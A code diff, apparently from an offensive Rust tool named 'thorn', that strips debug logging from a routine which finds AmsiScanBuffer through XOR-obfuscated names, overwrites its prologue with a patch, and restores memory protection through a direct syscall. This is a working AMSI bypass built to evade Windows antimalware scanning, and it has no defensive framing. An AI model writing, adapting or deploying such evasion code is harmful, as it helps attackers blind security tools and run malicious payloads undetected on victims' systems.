@@ -35,16 +35,6 @@ use windows::Win32::System::Memory::{
 use windows::Win32::Storage::FileSystem::{CreateFileA, FILE_ATTRIBUTE_NORMAL, FILE_SHARE_READ, OPEN_EXISTING};
 use windows::Win32::Foundation::CloseHandle;
 
-// ── Diagnostic log (remove after debugging) ─────────────────────────────────
-fn dbg_log(msg: &str) {
-    use std::fs::OpenOptions;
-    use std::io::Write;
-    let path = std::env::temp_dir().join("thorn_amsi.log");
-    if let Ok(mut f) = OpenOptions::new().create(true).append(true).open(&path) {
-        let _ = writeln!(f, "{msg}");
-    }
-}
-
 // ── Compile-time XOR obfuscation ─────────────────────────────────────────────
 
 const KEY: u8 = 0x4E;
@@ -220,29 +210,20 @@ unsafe fn rearm_patch() -> windows::core::Result<()> {
     let amsi_name = dec(&OBF_AMSI);
     let h_amsi = match GetModuleHandleA(PCSTR(amsi_name.as_ptr())) {
         Ok(h) => h,
-        Err(_) => { dbg_log("rearm: amsi.dll not loaded yet"); return Ok(()); }
+        Err(_) => return Ok(()), // amsi.dll not loaded yet — nothing to patch
     };
     let amsi_fn = dec(&OBF_AMSI_FN);
     let amsi_addr = match GetProcAddress(h_amsi, PCSTR(amsi_fn.as_ptr())) {
         Some(p) => p as u64,
-        None => { dbg_log("rearm: AmsiScanBuffer not found"); return Ok(()); }
+        None => return Ok(()),
     };
-    dbg_log(&format!("rearm: AmsiScanBuffer={:#x}", amsi_addr));
 
     // Idempotency check: if the prologue is already our patch, skip.
     let p = amsi_addr as *const u8;
     let already = (0..PATCH.len()).all(|i| *p.add(i) == PATCH[i]);
     if already {
-        dbg_log("rearm: already patched — skip");
         return Ok(());
     }
-
-    // Dump current prologue for the log.
-    let mut cur = [0u8; 16];
-    for i in 0..16 { cur[i] = *p.add(i); }
-    dbg_log(&format!("rearm: current bytes {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x}",
-        cur[0], cur[1], cur[2], cur[3], cur[4], cur[5], cur[6], cur[7],
-        cur[8], cur[9], cur[10], cur[11], cur[12], cur[13], cur[14], cur[15]));
 
     // Region covers the patch. Round to page boundary for safety.
     let mut base_ptr: *mut u8 = amsi_addr as *mut u8;
@@ -257,7 +238,6 @@ unsafe fn rearm_patch() -> windows::core::Result<()> {
         PAGE_READWRITE,
         &mut old_protect,
     );
-    dbg_log(&format!("rearm: protect RW ret={} old=0x{:x}", r1, old_protect));
     if r1 != 0 {
         return Ok(());
     }
@@ -267,25 +247,16 @@ unsafe fn rearm_patch() -> windows::core::Result<()> {
     for i in 0..PATCH.len() {
         *dst.add(i) = PATCH[i];
     }
-    dbg_log("rearm: patch written");
-
-    // Read back the bytes.
-    let mut verify = [0u8; 16];
-    for i in 0..16 { verify[i] = *p.add(i); }
-    dbg_log(&format!("rearm: readback {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x} {:02x}",
-        verify[0], verify[1], verify[2], verify[3], verify[4], verify[5], verify[6], verify[7],
-        verify[8], verify[9], verify[10], verify[11], verify[12], verify[13], verify[14], verify[15]));
 
     // Flip back to RX via direct syscall.
     let mut old2: u32 = 0;
-    let r2 = nt_protect_virtual_memory_syscall(
+    let _ = nt_protect_virtual_memory_syscall(
         CURRENT_PROCESS,
         &mut base_ptr,
         &mut size,
         PAGE_EXECUTE_READ,
         &mut old2,
     );
-    dbg_log(&format!("rearm: protect RX ret={}", r2));
 
     Ok(())
 }
